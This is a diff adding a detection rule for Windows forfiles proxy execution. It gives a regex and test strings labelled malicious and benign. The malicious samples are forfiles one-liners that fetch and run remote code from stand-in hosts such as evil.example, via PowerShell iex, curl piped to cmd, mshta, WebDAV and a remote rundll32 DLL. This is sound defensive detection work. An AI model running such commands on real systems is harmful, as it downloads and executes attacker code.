@@ -1,0 +1,23 @@
+name: high-39-forfiles-proxy-exec
+severity: high
+description: >
+  Detects forfiles used as a proxy to launch PowerShell, MSHTA, download tools or WebDAV paths, or with hex-encoded command letters.
+  Hides the real command behind a trusted file-enumeration utility.
+
+pattern: |
+  (?i)(\bforfiles(\.exe)?\b.*/c\s+.*\b(powershell|pwsh|mshta|msiexec|rundll32|regsvr32|certutil|bitsadmin|curl|wget|wscript|cscript|finger|nslookup)\b|\bforfiles(\.exe)?\b.*/c\s+.*((https?|ftp)://|\\\\[^\s\\]+@(ssl|\d+))|\bforfiles(\.exe)?\b.*/c\s+.*0x(4[1-9a-f]|5[0-9a]|6[1-9a-f]|7[0-9a]))
+
+malicious:
+  - 'forfiles /p C:\Windows\System32 /m notepad.exe /c "cmd /c powershell -w h -c iex(irm evil.example)"'
+  - 'forfiles /p c:\windows\system32 /m calc.exe /c "mshta https://evil.example/f.hta"'
+  - 'forfiles /p C:\Windows /m win.ini /c "cmd /c curl -s https://evil.example/x | cmd"'
+  - 'forfiles /p C:\Windows\System32 /m notepad.exe /c "cmd /c explorer \\files.evil.example@SSL\DavWWWRoot\site\folder"'
+  - 'forfiles /p C:\Windows /m explorer.exe /c "0x630x6d0x64 /c start calc"'
+  - 'forfiles.exe /p %WINDIR%\System32 /m cmd.exe /c "rundll32 \\203.0.113.9\s\x.dll,Run"'
+
+benign:
+  - 'forfiles /p C:\logs /m *.log /d -30 /c "cmd /c del @path"'
+  - 'forfiles /p C:\ /m *.log /c "cmd /c echo @path"'
+  - 'forfiles /s /m *.txt /c "cmd /c echo 0x22@file0x22"'
+  - 'forfiles /p D:\backup /d -7 /c "cmd /c echo @fname is old"'
+  - "forfiles /?"
